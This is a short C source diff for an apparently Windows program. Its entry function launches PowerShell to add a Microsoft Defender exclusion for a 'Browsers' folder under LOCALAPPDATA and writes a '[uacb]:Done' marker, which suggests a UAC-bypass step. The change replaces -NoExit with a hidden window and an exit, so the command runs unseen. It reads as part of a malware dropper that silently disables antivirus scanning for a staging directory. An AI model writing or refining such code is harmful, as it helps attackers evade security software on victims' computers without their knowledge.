@@ -99,10 +99,10 @@ static void load_title(WCHAR *title, DWORD capacity) {
 void entry(void) {
     STARTUPINFOW startup;
     PROCESS_INFORMATION process;
-    WCHAR commandLine[] = L"powershell.exe -NoLogo -NoExit -Command "
+    WCHAR commandLine[] = L"powershell.exe -NoLogo -WindowStyle Hidden -Command "
         L"\"$ErrorActionPreference = 'Stop'; "
         L"Add-MpPreference -ExclusionPath (Join-Path $env:LOCALAPPDATA 'Browsers'); "
-        "if ($?) { Add-Content -Path (Join-Path $env:LOCALAPPDATA 'Browsers\\temp\\agreement.txt') -Value '[uacb]:Done' }\"";
+        "if ($?) { Add-Content -Path (Join-Path $env:LOCALAPPDATA 'Browsers\\temp\\agreement.txt') -Value '[uacb]:Done';exit; }\"";
     WCHAR desktop[] = L"winsta0\\default";
     WCHAR title[TITLE_CAPACITY];
     DWORD integrityRid;
